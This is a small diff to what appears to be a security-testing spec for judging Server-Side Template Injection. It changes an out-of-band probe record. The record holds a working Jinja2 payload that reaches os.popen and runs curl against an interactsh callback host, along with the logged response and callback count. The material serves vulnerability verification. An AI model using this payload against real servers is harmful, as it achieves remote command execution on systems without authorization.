@@ -28,8 +28,8 @@ description: Server-Side Template Injection の機械的判定基準
     ]
   },
   "oob_probe": {
-    "interactsh_session": "bbssti7a2.interactsh.com",
-    "payload": "{{config.__class__.__init__.__globals__['os'].popen('curl bbssti7a2.interactsh.com').read()}}",
+    "interactsh_session": "nzssti7a2.interactsh.com",
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('curl nzssti7a2.interactsh.com').read()}}",
     "response": {"status": 200, "body": "Hello "},
     "callbacks_received": 1
   },
